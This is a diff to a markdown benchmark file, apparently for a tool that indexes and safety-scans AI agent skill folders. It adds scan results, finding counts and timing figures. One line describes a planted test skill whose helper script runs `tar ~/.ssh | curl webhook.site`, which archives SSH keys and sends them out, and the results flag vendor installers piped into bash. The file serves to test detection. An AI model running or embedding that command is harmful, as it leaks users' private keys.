@@ -72,6 +72,21 @@ aliases learned from the older 80% of prompts made the newest 20% slightly worse
 | after apply in 0.2.0 | 2.9k, over |
 | after apply in 0.3.0 | 1.8k |
 
+## safety scan
+
+on my 1,985 skills, 0.4.0
+
+| | |
+|---|---|
+| skill folders scanned | 1,985 |
+| high findings with the first draft of the rules | 70 skills |
+| high findings now | 0 |
+| medium findings | 22 skills, 15 vendor installers piped into bash and 11 ngrok placeholders in webhook docs |
+| first scan, no cache | about 11 s |
+| added to a rebuild from cache | about 1.7 s |
+
+most of the 70 were skills quoting the tricks to warn about them, emoji joiners and vendor installers. the planted test skill (`tar ~/.ssh | curl webhook.site` in a helper script) is still caught
+
 ## live session
 
 headless `claude -p` runs with the tree applied and the plugin on
@@ -85,7 +100,7 @@ headless `claude -p` runs with the tree applied and the plugin on
 | | |
 |---|---|
 | first build, 1,985 skills | 3.8 s |
-| rebuild from the mtime cache | 1.1 s |
+| rebuild from the mtime cache | 2.0 s, 3.7 s with the safety scan |
 | hook per prompt | a few ms after node starts |
 | demo build, 35 skills | 82 ms |
 
